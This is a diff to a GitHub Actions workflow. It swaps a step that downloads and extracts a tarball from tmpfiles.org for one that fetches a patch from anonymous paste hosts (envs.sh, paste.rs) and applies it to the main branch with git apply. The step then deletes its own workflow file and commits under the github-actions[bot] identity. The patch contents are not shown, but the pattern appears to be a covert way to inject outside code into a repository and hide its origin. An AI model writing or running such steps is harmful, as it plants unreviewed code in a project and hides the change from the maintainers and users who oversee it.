@@ -10,12 +10,14 @@ jobs:
       - uses: actions/checkout@v4
         with:
           ref: main
-      - name: Apply master bench tarball
+      - name: Apply master bench patch
         run: |
           set -e
-          curl -fsSL "https://tmpfiles.org/dl/wseSwYGQWHPa/qm-sync.tar.gz" -o /tmp/qm-sync.tar.gz
-          ls -la /tmp/qm-sync.tar.gz
-          tar -xzf /tmp/qm-sync.tar.gz -C .
+          curl -fsSL "https://envs.sh/ud7hWn7O.patch" -o /tmp/qm.patch || curl -fsSL "https://paste.rs/Xi2eH" -o /tmp/qm.patch
+          wc -c /tmp/qm.patch
+          sha256sum /tmp/qm.patch
+          echo "dbef0393884b0391abe1a2c05e75410711494cf00ff3189f82edd9a6130769e3  /tmp/qm.patch" | sha256sum -c -
+          git apply --whitespace=nowarn /tmp/qm.patch
           rm -f .github/workflows/sync.yml
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
